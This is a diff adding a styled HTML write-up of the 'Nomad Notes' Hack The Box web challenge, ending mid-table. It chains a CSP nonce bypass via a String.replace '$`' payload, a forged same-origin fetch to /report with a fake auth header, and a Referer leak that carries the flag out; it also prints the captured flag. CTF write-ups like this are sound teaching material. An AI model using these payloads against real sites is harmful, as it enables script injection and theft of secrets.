@@ -1,0 +1,1329 @@
+<title>Nomad Notes Writeup</title>
+<meta name="claude:viewport-fit-sides" content="cover">
+<link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Caveat:wght@600&amp;family=Inter:wght@400;500;600&amp;family=JetBrains+Mono:wght@400;600&amp;family=Space+Grotesk:wght@500;700&amp;display=swap">
+<style>
+  /* Layout: a document with a sticky contents rail, a postal-stamp hero,
+     and one airmail-stripe signature. */
+  :root {
+    color-scheme: light;
+    --bg: #f4f6fb;
+    --surface: #ffffff;
+    --surface-2: #eaeef8;
+    --surface-3: #dfe5f3;
+    --fg: #0f172a;
+    --muted: #59647a;
+    --line: #d5dbe8;
+    --line-strong: #b9c2d6;
+    --accent: #4338ca;
+    --accent-soft: #e3e1fb;
+    --gold: #8a6508;
+    --gold-soft: #f7ecc4;
+    --gold-bright: #eab308;
+    --stamp: #b42318;
+    --stamp-soft: #fbe4e1;
+    --code-bg: #0b1220;
+    --code-bg-2: #0e1729;
+    --code-fg: #d9e2f3;
+    --code-muted: #7d8ba6;
+    --code-line: #1d2942;
+    --syn-comment: #6f7f9d;
+    --syn-keyword: #e8b04b;
+    --syn-string: #8fd0ff;
+    --syn-number: #f0a6a0;
+    --syn-function: #b7a6ff;
+    --syn-tag: #8fd0ff;
+    --shadow: 0 18px 50px -28px rgba(15, 23, 42, 0.45);
+    --font-display: "Space Grotesk", "Inter", system-ui, sans-serif;
+    --font-body: "Inter", system-ui, -apple-system, "Segoe UI", sans-serif;
+    --font-mono: "JetBrains Mono", ui-monospace, SFMono-Regular, Menlo, Consolas, monospace;
+    --font-hand: "Caveat", "Segoe Print", cursive;
+  }
+
+  @media (prefers-color-scheme: dark) {
+    :root:not([data-theme="light"]) {
+      color-scheme: dark;
+      --bg: #080d18;
+      --surface: #0f1728;
+      --surface-2: #131e33;
+      --surface-3: #1a2742;
+      --fg: #e7edf9;
+      --muted: #9aa8c0;
+      --line: #22304c;
+      --line-strong: #33456a;
+      --accent: #9ba3ff;
+      --accent-soft: #1e2450;
+      --gold: #eab308;
+      --gold-soft: #2b2408;
+      --stamp: #ff8a80;
+      --stamp-soft: #3a1512;
+      --shadow: 0 18px 50px -24px rgba(0, 0, 0, 0.7);
+    }
+  }
+
+  :root[data-theme="dark"] {
+    color-scheme: dark;
+    --bg: #080d18;
+    --surface: #0f1728;
+    --surface-2: #131e33;
+    --surface-3: #1a2742;
+    --fg: #e7edf9;
+    --muted: #9aa8c0;
+    --line: #22304c;
+    --line-strong: #33456a;
+    --accent: #9ba3ff;
+    --accent-soft: #1e2450;
+    --gold: #eab308;
+    --gold-soft: #2b2408;
+    --stamp: #ff8a80;
+    --stamp-soft: #3a1512;
+    --shadow: 0 18px 50px -24px rgba(0, 0, 0, 0.7);
+  }
+
+  * { box-sizing: border-box; }
+
+  body {
+    margin: 0;
+    background: var(--bg);
+    color: var(--fg);
+    font-family: var(--font-body);
+    font-size: 16.5px;
+    line-height: 1.7;
+    -webkit-font-smoothing: antialiased;
+    overflow-x: hidden;
+    padding-left: max(16px, env(safe-area-inset-left, 0px));
+    padding-right: max(16px, env(safe-area-inset-right, 0px));
+    padding-block: 0 72px;
+  }
+
+  a {
+    color: var(--accent);
+    text-decoration-thickness: 1px;
+    text-underline-offset: 3px;
+  }
+  a:hover { color: var(--fg); }
+
+  :focus-visible {
+    outline: 2px solid var(--accent);
+    outline-offset: 3px;
+    border-radius: 4px;
+  }
+
+  .skip {
+    position: absolute;
+    left: -9999px;
+    top: 0;
+    background: var(--surface);
+    color: var(--fg);
+    padding: 10px 14px;
+    border: 1px solid var(--line-strong);
+    border-radius: 8px;
+    z-index: 20;
+  }
+  .skip:focus { left: 16px; top: 12px; }
+
+  .page { max-width: 1080px; margin-inline: auto; }
+
+  /* ---------- hero ---------- */
+  .hero {
+    position: relative;
+    margin-top: 28px;
+    background: var(--surface);
+    border: 1px solid var(--line);
+    border-radius: 22px;
+    overflow: hidden;
+    box-shadow: var(--shadow);
+  }
+  .hero-stripe {
+    height: 7px;
+    background: repeating-linear-gradient(
+      135deg,
+      var(--accent) 0 12px,
+      transparent 12px 22px,
+      var(--stamp) 22px 34px,
+      transparent 34px 44px
+    );
+    border-bottom: 1px solid var(--line);
+  }
+  .hero-inner {
+    display: grid;
+    grid-template-columns: minmax(0, 1fr) auto;
+    gap: 40px;
+    align-items: center;
+    padding: clamp(24px, 5vw, 46px);
+  }
+  .hero-copy { min-width: 0; }
+  .kicker {
+    margin: 0 0 12px;
+    font-family: var(--font-mono);
+    font-size: 0.7rem;
+    font-weight: 600;
+    letter-spacing: 0.16em;
+    text-transform: uppercase;
+    color: var(--gold);
+  }
+  h1 {
+    margin: 0 0 14px;
+    font-family: var(--font-display);
+    font-size: clamp(2.6rem, 6.4vw, 4.3rem);
+    font-weight: 700;
+    line-height: 0.98;
+    letter-spacing: -0.025em;
+    text-wrap: balance;
+  }
+  .lede {
+    margin: 0 0 18px;
+    max-width: 58ch;
+    color: var(--muted);
+    font-size: 1.02rem;
+    line-height: 1.65;
+  }
+  .byline {
+    margin: 0;
+    display: flex;
+    flex-wrap: wrap;
+    align-items: center;
+    gap: 8px 14px;
+    font-family: var(--font-mono);
+    font-size: 0.76rem;
+    color: var(--muted);
+  }
+  .byline a { color: var(--accent); text-decoration: none; border-bottom: 1px solid var(--accent); }
+  .byline .dot { color: var(--line-strong); }
+
+  /* ---------- flag stamp ---------- */
+  .stamp-wrap {
+    position: relative;
+    width: 300px;
+    max-width: 100%;
+    justify-self: end;
+  }
+  .stamp {
+    position: relative;
+    padding: 20px 20px 16px;
+    background: var(--surface-2);
+    border: 2px dashed var(--line-strong);
+    border-radius: 10px;
+    transform: rotate(-1.4deg);
+    box-shadow: var(--shadow);
+  }
+  .stamp .hand {
+    margin: 0 0 4px;
+    font-family: var(--font-hand);
+    font-size: 1.5rem;
+    line-height: 1.1;
+    color: var(--muted);
+  }
+  .stamp .flag {
+    display: block;
+    margin: 0 0 14px;
+    font-family: var(--font-mono);
+    font-size: 0.79rem;
+    line-height: 1.55;
+    color: var(--fg);
+    word-break: break-all;
+  }
+  .postmark {
+    position: absolute;
+    top: -24px;
+    right: -16px;
+    width: 102px;
+    height: 102px;
+    border: 3px double var(--stamp);
+    border-radius: 50%;
+    display: grid;
+    place-items: center;
+    transform: rotate(-13deg);
+    color: var(--stamp);
+    background: transparent;
+    opacity: 0.9;
+    pointer-events: none;
+  }
+  .postmark span {
+    font-family: var(--font-mono);
+    font-size: 0.55rem;
+    font-weight: 600;
+    letter-spacing: 0.1em;
+    text-transform: uppercase;
+    text-align: center;
+    line-height: 1.45;
+  }
+
+  .btn {
+    display: inline-flex;
+    align-items: center;
+    gap: 6px;
+    font-family: var(--font-mono);
+    font-size: 0.68rem;
+    font-weight: 600;
+    letter-spacing: 0.08em;
+    text-transform: uppercase;
+    color: var(--fg);
+    background: var(--surface);
+    border: 1px solid var(--line-strong);
+    border-radius: 7px;
+    padding: 5px 10px;
+    cursor: pointer;
+  }
+  .btn:hover { border-color: var(--accent); color: var(--accent); }
+
+  /* ---------- shell + rail ---------- */
+  .shell {
+    display: grid;
+    grid-template-columns: 196px minmax(0, 1fr);
+    gap: 56px;
+    align-items: start;
+    padding-block: 44px 0;
+  }
+  .rail {
+    position: sticky;
+    top: calc(env(safe-area-inset-top, 0px) + 28px);
+    display: flex;
+    flex-direction: column;
+    gap: 8px;
+    min-width: 0;
+  }
+  .rail-label {
+    margin: 0 0 6px;
+    font-family: var(--font-mono);
+    font-size: 0.66rem;
+    font-weight: 600;
+    letter-spacing: 0.16em;
+    text-transform: uppercase;
+    color: var(--muted);
+  }
+  .toc {
+    list-style: none;
+    margin: 0;
+    padding: 0;
+    border-left: 1px solid var(--line);
+    display: flex;
+    flex-direction: column;
+  }
+  .toc a {
+    display: block;
+    padding: 4px 0 4px 14px;
+    margin-left: -1px;
+    border-left: 2px solid transparent;
+    color: var(--muted);
+    font-size: 0.85rem;
+    text-decoration: none;
+  }
+  .toc a:hover { color: var(--fg); border-left-color: var(--gold-bright); }
+  .rail-note {
+    margin-top: 18px;
+    padding: 12px;
+    border: 1px dashed var(--line-strong);
+    border-radius: 10px;
+    font-size: 0.76rem;
+    line-height: 1.5;
+    color: var(--muted);
+  }
+  .rail-note strong { color: var(--fg); display: block; font-size: 0.78rem; margin-bottom: 2px; }
+
+  .doc { min-width: 0; }
+  .doc p, .doc li { max-width: 68ch; }
+  .doc p { margin: 0 0 14px; }
+  .doc ul, .doc ol { margin: 0 0 18px; padding-left: 22px; }
+  .doc li { margin-bottom: 6px; }
+
+  .section { margin-top: 56px; scroll-margin-top: 32px; }
+  .doc > .section:first-child { margin-top: 0; }
+  .eyebrow {
+    margin: 0 0 10px;
+    display: flex;
+    align-items: center;
+    gap: 12px;
+    font-family: var(--font-mono);
+    font-size: 0.68rem;
+    font-weight: 600;
+    letter-spacing: 0.16em;
+    text-transform: uppercase;
+    color: var(--gold);
+  }
+  .eyebrow::after { content: ""; height: 1px; flex: 1; background: var(--line); }
+  h2 {
+    margin: 0 0 16px;
+    font-family: var(--font-display);
+    font-size: clamp(1.5rem, 3vw, 2.05rem);
+    font-weight: 700;
+    line-height: 1.12;
+    letter-spacing: -0.015em;
+    text-wrap: balance;
+  }
+  h3 {
+    margin: 28px 0 10px;
+    font-family: var(--font-display);
+    font-size: 1.1rem;
+    font-weight: 700;
+    letter-spacing: -0.005em;
+  }
+
+  code.inline {
+    font-family: var(--font-mono);
+    font-size: 0.84em;
+    background: var(--surface-2);
+    border: 1px solid var(--line);
+    border-radius: 5px;
+    padding: 0.08em 0.34em;
+    word-break: break-word;
+  }
+  strong { font-weight: 600; }
+
+  /* ---------- chain cards ---------- */
+  .chain { display: grid; gap: 12px; margin: 22px 0 6px; }
+  .chain-card {
+    display: grid;
+    grid-template-columns: 52px minmax(0, 1fr);
+    gap: 16px;
+    padding: 18px;
+    background: var(--surface);
+    border: 1px solid var(--line);
+    border-radius: 14px;
+  }
+  .chain-num {
+    width: 44px;
+    height: 44px;
+    border: 2px dashed var(--gold);
+    border-radius: 50%;
+    display: grid;
+    place-items: center;
+    font-family: var(--font-display);
+    font-size: 1.15rem;
+    font-weight: 700;
+    color: var(--gold);
+  }
+  .chain-card h3 { margin: 0 0 3px; font-size: 1rem; }
+  .chain-card p { margin: 0; color: var(--muted); font-size: 0.93rem; line-height: 1.6; }
+
+  /* ---------- note ---------- */
+  .note {
+    margin: 18px 0 22px;
+    padding: 14px 16px;
+    background: var(--gold-soft);
+    border-left: 3px solid var(--gold-bright);
+    border-radius: 0 10px 10px 0;
+    max-width: 68ch;
+  }
+  .note p { margin: 0; font-size: 0.93rem; }
+  .note p + p { margin-top: 8px; }
+  .note .tag {
+    display: inline-block;
+    margin-bottom: 4px;
+    font-family: var(--font-mono);
+    font-size: 0.64rem;
+    font-weight: 600;
+    letter-spacing: 0.12em;
+    text-transform: uppercase;
+    color: var(--gold);
+  }
+
+  /* ---------- code ---------- */
+  .code {
+    margin: 16px 0 22px;
+    border: 1px solid var(--code-line);
+    border-radius: 12px;
+    overflow: hidden;
+    background: var(--code-bg);
+  }
+  .code-head {
+    display: flex;
+    align-items: center;
+    justify-content: space-between;
+    gap: 12px;
+    padding: 8px 14px;
+    background: var(--code-bg-2);
+    border-bottom: 1px solid var(--code-line);
+    color: var(--code-muted);
+    font-family: var(--font-mono);
+    font-size: 0.66rem;
+    font-weight: 600;
+    letter-spacing: 0.1em;
+    text-transform: uppercase;
+  }
+  .code pre { margin: 0; padding: 16px; overflow-x: auto; }
+  .code code {
+    font-family: var(--font-mono);
+    font-size: 0.82rem;
+    line-height: 1.65;
+    color: var(--code-fg);
+    background: transparent;
+    white-space: pre;
+  }
+  .copy {
+    font-family: var(--font-mono);
+    font-size: 0.62rem;
+    font-weight: 600;
+    letter-spacing: 0.08em;
+    text-transform: uppercase;
+    color: var(--code-muted);
+    background: transparent;
+    border: 1px solid var(--code-line);
+    border-radius: 6px;
+    padding: 3px 8px;
+    cursor: pointer;
+    flex: none;
+  }
+  .copy:hover { color: var(--code-fg); border-color: var(--code-muted); }
+
+  .hljs-comment, .hljs-quote { color: var(--syn-comment); font-style: italic; }
+  .hljs-keyword, .hljs-selector-tag, .hljs-literal, .hljs-type { color: var(--syn-keyword); }
+  .hljs-string, .hljs-attr, .hljs-template-tag, .hljs-regexp { color: var(--syn-string); }
+  .hljs-number { color: var(--syn-number); }
+  .hljs-title, .hljs-function .hljs-title, .hljs-built_in, .hljs-title.function_ { color: var(--syn-function); }
+  .hljs-tag, .hljs-name, .hljs-selector-id, .hljs-selector-class { color: var(--syn-tag); }
+  .hljs-variable, .hljs-params, .hljs-property { color: var(--code-fg); }
+  .hljs-meta { color: var(--syn-keyword); }
+
+  /* ---------- tables ---------- */
+  .table-wrap {
+    margin: 16px 0 22px;
+    border: 1px solid var(--line);
+    border-radius: 12px;
+    overflow-x: auto;
+    background: var(--surface);
+  }
+  table { border-collapse: collapse; width: 100%; min-width: 540px; font-size: 0.89rem; }
+  th, td { text-align: left; padding: 10px 14px; border-bottom: 1px solid var(--line); vertical-align: top; }
+  th {
+    font-family: var(--font-mono);
+    font-size: 0.66rem;
+    font-weight: 600;
+    letter-spacing: 0.1em;
+    text-transform: uppercase;
+    color: var(--muted);
+    background: var(--surface-2);
+  }
+  tr:last-child td { border-bottom: 0; }
+  td code {
+    font-family: var(--font-mono);
+    font-size: 0.82em;
+    color: var(--fg);
+    background: var(--surface-2);
+    border: 1px solid var(--line);
+    border-radius: 4px;
+    padding: 0.05em 0.3em;
+  }
+
+  /* ---------- itinerary ---------- */
+  .route { list-style: none; margin: 22px 0 8px; padding: 0; }
+  .route li {
+    position: relative;
+    display: grid;
+    grid-template-columns: 34px minmax(0, 1fr);
+    gap: 16px;
+    padding-bottom: 20px;
+  }
+  .route li::before {
+    content: "";
+    position: absolute;
+    left: 16px;
+    top: 30px;
+    bottom: 0;
+    border-left: 2px dashed var(--line-strong);
+  }
+  .route li:last-child::before { display: none; }
+  .node {
+    position: relative;
+    z-index: 1;
+    width: 34px;
+    height: 34px;
+    border: 2px solid var(--accent);
+    border-radius: 50%;
+    display: grid;
+    place-items: center;
+    background: var(--surface);
+    color: var(--accent);
+    font-family: var(--font-mono);
+    font-size: 0.68rem;
+    font-weight: 600;
+  }
+  .route .actor {
+    display: flex;
+    flex-wrap: wrap;
+    align-items: center;
+    gap: 8px;
+    font-family: var(--font-mono);
+    font-size: 0.66rem;
+    font-weight: 600;
+    letter-spacing: 0.12em;
+    text-transform: uppercase;
+    color: var(--muted);
+  }
+  .route p { margin: 3px 0 0; font-size: 0.93rem; max-width: 62ch; }
+  .badge {
+    display: inline-block;
+    font-family: var(--font-mono);
+    font-size: 0.6rem;
+    font-weight: 600;
+    letter-spacing: 0.08em;
+    padding: 1px 7px;
+    border: 1px solid var(--line-strong);
+    border-radius: 999px;
+    color: var(--muted);
+    text-transform: uppercase;
+  }
+  .badge-bot { border-color: var(--gold); color: var(--gold); }
+
+  /* ---------- fixes ---------- */
+  .fixes { display: grid; gap: 12px; margin: 20px 0 8px; }
+  .fix {
+    padding: 16px 18px;
+    background: var(--surface);
+    border: 1px solid var(--line);
+    border-radius: 12px;
+  }
+  .fix .label {
+    display: block;
+    margin-bottom: 4px;
+    font-family: var(--font-mono);
+    font-size: 0.64rem;
+    font-weight: 600;
+    letter-spacing: 0.12em;
+    text-transform: uppercase;
+    color: var(--gold);
+  }
+  .fix p { margin: 0; font-size: 0.92rem; max-width: 66ch; }
+  .fix p + p { margin-top: 6px; }
+
+  /* ---------- references / footer ---------- */
+  .refs { margin: 0; padding-left: 20px; }
+  .refs li { margin-bottom: 8px; font-size: 0.94rem; max-width: 68ch; }
+
+  .footer {
+    margin-top: 64px;
+    padding-top: 22px;
+    border-top: 1px solid var(--line);
+    display: flex;
+    flex-wrap: wrap;
+    justify-content: space-between;
+    align-items: center;
+    gap: 16px;
+  }
+  .author { display: flex; align-items: center; gap: 12px; }
+  .avatar {
+    width: 38px;
+    height: 38px;
+    border-radius: 50%;
+    background: var(--accent-soft);
+    border: 1px solid var(--line);
+    display: grid;
+    place-items: center;
+    font-family: var(--font-display);
+    font-weight: 700;
+    color: var(--accent);
+  }
+  .author p { margin: 0; font-size: 0.86rem; line-height: 1.4; }
+  .author .who { font-weight: 600; }
+  .author .where { color: var(--muted); font-family: var(--font-mono); font-size: 0.72rem; }
+  .footer .fine { margin: 0; color: var(--muted); font-size: 0.76rem; max-width: 42ch; }
+
+  @media (max-width: 920px) {
+    .shell { grid-template-columns: minmax(0, 1fr); gap: 26px; padding-block: 30px 0; }
+    .rail { position: static; }
+    .toc { flex-direction: row; flex-wrap: wrap; gap: 8px; border-left: 0; }
+    .toc a {
+      margin: 0;
+      padding: 4px 11px;
+      border: 1px solid var(--line);
+      border-radius: 999px;
+      font-size: 0.78rem;
+    }
+    .toc a:hover { border-color: var(--gold); }
+    .rail-note { display: none; }
+  }
+
+  @media (max-width: 760px) {
+    .hero-inner { grid-template-columns: minmax(0, 1fr); gap: 30px; }
+    .stamp-wrap { justify-self: start; }
+    .postmark { width: 88px; height: 88px; top: -20px; right: -10px; }
+    .postmark span { font-size: 0.48rem; }
+  }
+
+  @media (prefers-reduced-motion: reduce) {
+    * { transition: none !important; scroll-behavior: auto !important; }
+  }
+</style>
+
+<a class="skip" href="#main">Skip to writeup</a>
+
+<div class="page">
+  <header class="hero">
+    <div class="hero-stripe" aria-hidden="true"></div>
+    <div class="hero-inner">
+      <div class="hero-copy">
+        <p class="kicker">Hack The Box · Web · Medium</p>
+        <h1>Nomad Notes</h1>
+        <p class="lede">
+          A postcard generator, a strict nonce-based CSP, and a bot that reviews cards from
+          inside the server. The flag never appears in a normal page. It leaves once, inside a
+          privileged URL, and this is the chain that carries it out.
+        </p>
+        <p class="byline">
+          <span>by tac3t</span>
+          <span class="dot" aria-hidden="true">·</span>
+          <a href="https://github.com/tac3t">github.com/tac3t</a>
+          <span class="dot" aria-hidden="true">·</span>
+          <span>November 2026</span>
+        </p>
+      </div>
+
+      <div class="stamp-wrap">
+        <div class="stamp">
+          <p class="hand">delivered by referer</p>
+          <code class="flag" id="flag-text">HTB{WH3N_N0NC3S_W4ND3R_TH3_R3F_W1LL_SCR34M}</code>
+          <button class="btn" type="button" id="copy-flag" data-copy="#flag-text">Copy flag</button>
+          <div class="postmark" aria-hidden="true">
+            <span>localhost<br>:3000<br>delivered</span>
+          </div>
+        </div>
+      </div>
+    </div>
+  </header>
+
+  <div class="shell">
+    <nav class="rail" aria-label="Contents">
+      <p class="rail-label">Contents</p>
+      <ul class="toc">
+        <li><a href="#tldr">The chain</a></li>
+        <li><a href="#recon">Recon</a></li>
+        <li><a href="#branch">Privileged branch</a></li>
+        <li><a href="#bug1">Bug I — nonce bypass</a></li>
+        <li><a href="#bug2">Bug II — forged report</a></li>
+        <li><a href="#bug3">Bug III — referer leak</a></li>
+        <li><a href="#itinerary">Itinerary</a></li>
+        <li><a href="#exploit">Exploit</a></li>
+        <li><a href="#fixes">Fixes</a></li>
+        <li><a href="#references">References</a></li>
+      </ul>
+      <div class="rail-note">
+        <strong>Flag</strong>
+        Captured from the <code class="inline">Referer</code> header of the privileged bot visit.
+      </div>
+    </nav>
+
+    <main class="doc" id="main">
+      <section class="section" id="tldr">
+        <p class="eyebrow">The chain</p>
+        <h2>Three bugs, one postcard</h2>
+        <p>
+          The flag is loaded once at startup and is used in exactly one place: a privileged
+          branch of <code class="inline">POST /report</code> that makes the server's bot visit
+          <code class="inline">/destinations?name=&lt;header&gt;&amp;flag=&lt;FLAG&gt;</code>.
+          Everything below exists to reach that branch and to get its URL off the server.
+        </p>
+
+        <div class="chain">
+          <article class="chain-card">
+            <div class="chain-num" aria-hidden="true">I</div>
+            <div>
+              <h3>A replacement-string CSP bypass</h3>
+              <p>
+                The template renderer passes attacker input as the replacement string of
+                <code class="inline">String.replace</code>. A backtick survives escaping, and
+                <code class="inline">$`</code> expands to the line prefix — closing a JS string
+                inside a script the CSP already trusts.
+              </p>
+            </div>
+          </article>
+          <article class="chain-card">
+            <div class="chain-num" aria-hidden="true">II</div>
+            <div>
+              <h3>A forged loopback report</h3>
+              <p>
+                The bot's own page fetches <code class="inline">/report</code> from localhost.
+                Chrome adds the matching Origin automatically, and the attacker sets
+                <code class="inline">x-carta-auth-key</code> to anything — the check is
+                presence-only, and the value is reflected into the privileged URL.
+              </p>
+            </div>
+          </article>
+          <article class="chain-card">
+            <div class="chain-num" aria-hidden="true">III</div>
+            <div>
+              <h3>An unsafe Referer leak</h3>
+              <p>
+                <code class="inline">/destinations</code> reflects <code class="inline">name</code>
+                unescaped. A meta referrer of <code class="inline">unsafe-url</code> plus a meta
+                refresh sends the full privileged URL — flag included — to the callback.
+              </p>
+            </div>
+          </article>
+        </div>
+
+        <div class="note">
+          <span class="tag">Result</span>
+          <p>
+            The callback receives
+            <code class="inline">flag=HTB%7BWH3N_N0NC3S_W4ND3R_TH3_R3F_W1LL_SCR34M%7D</code>
+            in its <code class="inline">Referer</code> header.
+          </p>
+        </div>
+      </section>
+
+      <section class="section" id="recon">
+        <p class="eyebrow">Recon</p>
+        <h2>What the app exposes</h2>
+        <p>The challenge ships its source; these are the pieces that matter.</p>
+
+        <div class="table-wrap">
+          <table>
+            <thead>
+              <tr><th>Route</th><th>What it does</th></tr>
+            </thead>
+            <tbody>
+              <tr><td><code>GET /</code></td><td>Postcard creator form</td></tr>
+              <tr><td><code>GET /postcard</code></td><td>Renders a card from <code>recipient</code>, <code>sender</code>, <code>message</code>, <code>secret</code></td></tr>
+              <tr><td><code>GET /destinations</code></td><td>Renders a destinations page from <code>name</code></td></tr>
+              <tr><td><code>POST /report</code></td><td>Asks the Puppeteer bot to visit a path, or a privileged URL</td></tr>
+            </tbody>
+          </table>
+        </div>
+
+        <p>
+          Every dynamic response gets a fresh nonce and a strict CSP:
+        </p>
+
+        <figure class="code">
+          <figcaption class="code-head"><span>app.js — CSP</span></figcaption>
+          <pre><code class="language-http">default-src 'none';
+connect-src 'self';
+script-src 'nonce-&lt;random 24 bytes base64url&gt;';
+style-src 'self';
+img-src 'self';
+frame-src 'none';
+object-src 'none';
+base-uri 'none';
+form-action 'self';
+frame-ancestors 'none';
+require-trusted-types-for 'script';</code></pre>
+        </figure>
+
+        <p>
+          The flag is read at startup and never rendered on a normal page. The
+          <code class="inline">Dockerfile</code> copies it to <code class="inline">/app/flag.txt</code>;
+          the controller holds it in memory and only interpolates it into the privileged bot URL.
+          That makes the challenge a pure question of reaching and leaking that one visit.
+        </p>
+      </section>
+
+      <section class="section" id="branch">
+        <p class="eyebrow">The privileged branch</p>
+        <h2>The flag inside a bot visit</h2>
+
+        <figure class="code">
+          <figcaption class="code-head"><span>controllers.js — report</span></figcaption>
+          <pre><code class="language-javascript">const report = (req, res) =&gt; {
+  const { path = `http://${HOST}:${PORT}/` } = req.body;
+  const headers = req.headers;
+
+  if (isLoopback(req.socket.remoteAddress) &amp;&amp;
+      isAllowedOrigin(headers.origin) &amp;&amp;
+      headers['x-carta-auth-key']) {
+    botVisit(`http://${HOST}:${PORT}/destinations?name=${encodeURIComponent(headers['x-carta-auth-key'])}&amp;flag=${encodeURIComponent(FLAG)}`);
+  } else {
+    botVisit(`http://${HOST}:${PORT}/${path}`);
+  }
+
+  res.redirect(/* success postcard */);
+};</code></pre>
+        </figure>
+
+        <p>
+          <code class="inline">isLoopback()</code> accepts only <code class="inline">127.0.0.1</code>
+          and <code class="inline">::1</code>; <code class="inline">isAllowedOrigin()</code> compares
+          the Origin header to <code class="inline">http://localhost:3000</code>. The third check is
+          only presence: no shared secret is compared. The header value is then reflected into the
+          <code class="inline">name</code> parameter of the privileged URL, so the attacker controls
+          the HTML rendered in the visit that contains the flag.
+        </p>
+
+        <div class="table-wrap">
+          <table>
+            <thead>
+              <tr><th>Check</th><th>Requirement</th><th>How the bot's fetch satisfies it</th></tr>
+            </thead>
+            <tbody>
+              <tr>
+                <td><code>isLoopback</code></td>
+                <td>Client address is <code>127.0.0.1</code> or <code>::1</code></td>
+                <td>The bot's Chromium runs in the same container and connects to <code>localhost</code></td>
+              </tr>
+              <tr>
+                <td><code>isAllowedOrigin</code></td>
+                <td>Origin equals <code>http://localhost:3000</code></td>
+                <td>Chrome adds <code>Origin: http://localhost:3000</code> to the same-origin POST</td>
+              </tr>
+              <tr>
+                <td><code>x-carta-auth-key</code></td>
+                <td>Header is present (value unchecked)</td>
+                <td>The injected <code>fetch()</code> sets it to any attacker-chosen value</td>
+              </tr>
+            </tbody>
+          </table>
+        </div>
+
+        <p>
+          The bot launches a fresh Chromium per visit and is fire-and-forget: <code class="inline">botVisit()</code>
+          is called without <code class="inline">await</code>. In the deployed instance the internal origin was
+          <code class="inline">http://localhost:3000</code>, which the leaked Referer later confirmed.
+        </p>
+      </section>
+
+      <section class="section" id="bug1">
+        <p class="eyebrow">Bug I · CSP nonce bypass</p>
+        <h2>Escaping that never touched the dollar sign</h2>
+
+        <p>
+          The postcard page embeds the secret in an inline script that carries the request's nonce:
+        </p>
+
+        <figure class="code">
+          <figcaption class="code-head"><span>postcard.html</span></figcaption>
+          <pre><code class="language-html">&lt;script nonce={{ nonce }}&gt;let secret = "{{ secret }}";&lt;/script&gt;</code></pre>
+        </figure>
+
+        <p>The renderer is hand-rolled and uses a string replacement:</p>
+
+        <figure class="code">
+          <figcaption class="code-head"><span>utils.js — the renderer</span></figcaption>
+          <pre><code class="language-javascript">function escape(str) {
+  return str.replace(/&amp;/g, "&amp;amp;").replace(/&lt;/g, "&amp;lt;").replace(/&gt;/g, "&amp;gt;")
+            .replace(/"/g, "&amp;quot;").replace(/'/g, "&amp;#39;");
+}
+
+function renderTemplate(template, data) {
+  for (const key in data) {
+    const value = data[key];
+    template = template.split('\n').map(line =&gt;
+      line.includes(`{{ ${key} }}`)
+        ? line.replace(`{{ ${key} }}`, value)   // replacement-string semantics
+        : line
+    ).join('\n');
+  }
+  return template;
+}</code></pre>
+        </figure>
+
+        <p>
+          <code class="inline">String.prototype.replace</code> interprets these sequences in a
+          replacement <em>string</em>:
+        </p>
+
+        <div class="table-wrap">
+          <table>
+            <thead>
+              <tr><th>Pattern</th><th>Expands to</th></tr>
+            </thead>
+            <tbody>
+              <tr><td><code>$$</code></td><td>A literal <code>$</code></td></tr>
+              <tr><td><code>$&amp;</code></td><td>The matched substring</td></tr>
+              <tr><td><code>$`</code></td><td>Everything before the match in the line</td></tr>
+              <tr><td><code>$'</code></td><td>Everything after the match in the line</td></tr>
+              <tr><td><code>$n</code></td><td>A capture group (not applicable here)</td></tr>
+            </tbody>
+          </table>
+        </div>
+
+        <p>
+          <code class="inline">escape()</code> neutralizes <code class="inline">&amp; &lt; &gt; " '</code>
+          but not the backtick or the dollar sign. So <code class="inline">$`</code> survives escaping
+          and is expanded by the renderer. Send this as the secret:
+        </p>
+
+        <figure class="code">
+          <figcaption class="code-head"><span>secret parameter</span></figcaption>
+          <pre><code class="language-js">$`;alert(1)//</code></pre>
+        </figure>
+
+        <p>The rendered line becomes:</p>
+
+        <figure class="code">
+          <figcaption class="code-head"><span>rendered HTML — verified</span></figcaption>
+          <pre><code class="language-html">&lt;script nonce=g5az6LNZ9S5CQq0xc-o06CDyxH9b1YNI&gt;let secret = "  &lt;script nonce=g5az6LNZ9S5CQq0xc-o06CDyxH9b1YNI&gt;let secret = ";alert(1)//";&lt;/script&gt;</code></pre>
+        </figure>
+
+        <p>
+          The duplicated prefix ends with a <code class="inline">"</code>, which closes the JS string
+          literal. <code class="inline">alert(1)</code> is now an ordinary statement in the same script,
+          and the trailing <code class="inline">//</code> comments out the template's leftover
+          <code class="inline">";</code>. The literal <code class="inline">&lt;script ...&gt;</code>
+          text sits inside the first string: HTML's script data state does not end at an opening tag,
+          only at <code class="inline">&lt;/script</code>.
+        </p>
+
+        <div class="note">
+          <span class="tag">Why CSP and Trusted Types do not help</span>
+          <p>
+            This is not nonce prediction or theft. The attacker injects into the raw text of an
+            element that already carries the valid nonce. The page itself emits attacker code with a
+            trusted marker, so <code class="inline">script-src 'nonce-…'</code> and
+            <code class="inline">require-trusted-types-for 'script'</code> are satisfied by construction.
+          </p>
+        </div>
+
+        <p>
+          The injected JS cannot contain raw <code class="inline">&amp; &lt; &gt; " '</code>
+          (they are escaped) and must avoid stray <code class="inline">$</code> replacement patterns.
+          The exploit uses backtick template literals and <code class="inline">\xNN</code> escapes so the
+          source survives escaping and evaluates to the intended runtime strings.
+        </p>
+      </section>
+
+      <section class="section" id="bug2">
+        <p class="eyebrow">Bug II · Forged privileged request</p>
+        <h2>Making the bot ask for the flag</h2>
+
+        <p>
+          The injected script runs on the bot's page, which is <code class="inline">http://localhost:3000</code>.
+          A same-origin <code class="inline">fetch()</code> from that page satisfies all three checks at once:
+        </p>
+
+        <figure class="code">
+          <figcaption class="code-head"><span>injected fetch</span></figcaption>
+          <pre><code class="language-javascript">fetch(`/report`, {
+  method: `POST`,
+  headers: {
+    [`x-carta-auth-key`]: STAGE2,
+    [`content-type`]: `application/x-www-form-urlencoded`
+  },
+  body: `path=destinations`
+})</code></pre>
+        </figure>
+
+        <p>
+          The <code class="inline">content-type</code> header is essential. <code class="inline">express.urlencoded()</code>
+          only parses bodies with that media type, and in Express 5 <code class="inline">req.body</code>
+          stays <code class="inline">undefined</code> otherwise. The handler destructures
+          <code class="inline">req.body</code> before the branch check, so the request throws first.
+          Verified against the live instance:
+        </p>
+
+        <div class="table-wrap">
+          <table>
+            <thead>
+              <tr><th>Request to <code>/report</code></th><th>Result</th></tr>
+            </thead>
+            <tbody>
+              <tr><td>No body, no Content-Type</td><td>500</td></tr>
